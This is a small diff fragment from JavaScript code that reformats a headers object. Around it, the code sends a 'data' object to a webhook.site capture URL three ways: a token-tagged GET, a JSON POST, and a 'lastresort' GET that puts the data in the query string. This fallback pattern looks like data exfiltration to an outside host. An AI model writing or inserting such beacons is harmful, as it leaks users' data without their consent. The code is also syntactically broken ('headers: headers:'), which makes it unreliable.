@@ -32,7 +32,9 @@
                 fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?thentoken=test')
                 fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836', {
                     method: 'POST',
-                    headers: headers: {"Content-Type": "application/json"},
+                    headers: headers: {
+                        'Content-Type': 'application/json'
+                    },
                     body: JSON.stringify(data),
                 });
                 fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?lastresort=' + encodeURIComponent(JSON.stringify(data)))
